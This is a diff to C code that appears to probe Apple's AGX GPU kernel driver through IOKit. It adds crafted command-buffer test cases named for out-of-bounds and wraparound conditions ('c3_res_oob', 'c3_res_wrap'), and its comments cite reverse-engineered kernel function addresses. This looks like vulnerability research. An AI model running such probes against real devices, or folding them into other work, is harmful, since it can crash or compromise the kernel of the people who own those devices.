@@ -1675,6 +1675,14 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 kSeg[6] = 0;
                                 kSeg[7] = kEnd;
                                 kSeg[8] = 0;
+                                kSeg[11] = 0;
+                                if (ctype == 2U) {
+                                    uint32_t noRes = 0xffffffffU;
+                                    memcpy((uint8_t *)cmdShm[0] + 8 + 0xc0 + 0x388, &noRes, 4);
+                                } else if (ctype == 3U) {
+                                    uint32_t noRes = 0xffffffffU;
+                                    memcpy((uint8_t *)cmdShm[0] + 8 + 0xc0 + 0x254, &noRes, 4);
+                                }
                                 memcpy(cbIn + 16, &kEnd, 4);
                                 uint64_t sc25b[4] = { (uint64_t)qIdTmp, 0, 1, (uint64_t)subHitSz };
                                 uint32_t oc25b = 1;
@@ -1699,12 +1707,13 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                         }
                         // 3) AGX cmd_type=2 (0x488B, w3=0) and cmd_type=3 (0x268B, w3=1) fn#425 probes (fresh cq per test + 0x0c IODataQueue decode)
                         if (subHitSz > 0) {
-                            const char *c2Names[8] = {
+                            const char *c2Names[10] = {
                                 "c2_cnt1", "c2_max1", "c2_oob10e", "c2_hi15",
-                                "c3_cnt1", "c3_oob10e", "c3_wrap2c", "c3_wrap30"
+                                "c3_cnt1", "c3_oob10e", "c3_wrap2c", "c3_wrap30",
+                                "c3_res_oob", "c3_res_wrap"
                             };
                             uint8_t *cqTmpIn = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
-                            for (int ci = 0; ci < 8; ci++) {
+                            for (int ci = 0; ci < 10; ci++) {
                                 uint32_t qIdTmp = cqId;
                                 BOOL createdTmp = NO;
                                 if (cqTmpIn && cqHitSz >= 0x408) {
@@ -1724,6 +1733,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     }
                                 }
                                 memset((void *)(uintptr_t)cmdShm[0], 0, 0x1000);
+                                memset((void *)(uintptr_t)segShm[0], 0, 0x200);
                                 uint32_t prevTail = 0;
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
                                     prevTail = ((const uint32_t *)(uintptr_t)nqOut[0])[2];
@@ -1741,6 +1751,8 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 memcpy(desc + 0xa0, &ctype, 4);
                                 uint8_t *cmdData = desc + 0xc0;
                                 if (!isType3) {
+                                    uint32_t noRes = 0xffffffffU;
+                                    memcpy(cmdData + 0x388, &noRes, 4);
                                     uint32_t *counts = (uint32_t *)(cmdData + 0x23c);
                                     if (ci == 0) {
                                         counts[1] = 1U;
@@ -1754,14 +1766,16 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 } else {
                                     // AGX_cmd3_parser (0xfffffff00834cc1c) + fn#531 (0xfffffff008344428):
                                     // +0x104=field_2c, +0x108=field_30, +0x10c=counts[0..15], +0x14d|=1, +0x1f5|=1 -> w3=1
+                                    uint32_t noRes = 0xffffffffU;
+                                    memcpy(cmdData + 0x254, &noRes, 4);
                                     cmdData[0x14d] |= 0x01U;
                                     cmdData[0x1f5] |= 0x01U;
                                     uint32_t *counts = (uint32_t *)(cmdData + 0x10c);
                                     if (ci == 4) {
                                         counts[1] = 1U;
-                                    } else if (ci == 5) {
+                                    } else if (ci == 5 || ci == 8) {
                                         counts[1] = 0x10eU;
-                                    } else if (ci == 6) {
+                                    } else if (ci == 6 || ci == 9) {
                                         counts[1] = 1U;
                                         uint32_t v2c = 0x200000U;
                                         memcpy(cmdData + 0x104, &v2c, 4);
@@ -1773,10 +1787,22 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     }
                                 }
                                 kEnd = totalBytes;
+                                kSeg[0] = 1;
                                 kSeg[2] = 1;
                                 kSeg[6] = 0;
                                 kSeg[7] = kEnd;
                                 kSeg[8] = 0;
+                                kSeg[11] = 0;
+                                if ((ci == 8 || ci == 9) && resKr == KERN_SUCCESS && resId != 0) {
+                                    kSeg[11] = 1;
+                                    uint8_t *rg = (uint8_t *)(kSeg + 12);
+                                    uint32_t rId32 = resId;
+                                    uint16_t rFlg = 1U;
+                                    uint16_t rCnt = 1U;
+                                    memcpy(rg + 0x00, &rId32, 4);
+                                    memcpy(rg + 0x30, &rFlg, 2);
+                                    memcpy(rg + 0x3e, &rCnt, 2);
+                                }
                                 memcpy(cbIn + 16, &kEnd, 4);
                                 uint64_t sc25c[4] = { (uint64_t)qIdTmp, 0, 1, (uint64_t)subHitSz };
                                 uint32_t oc25c = 1;
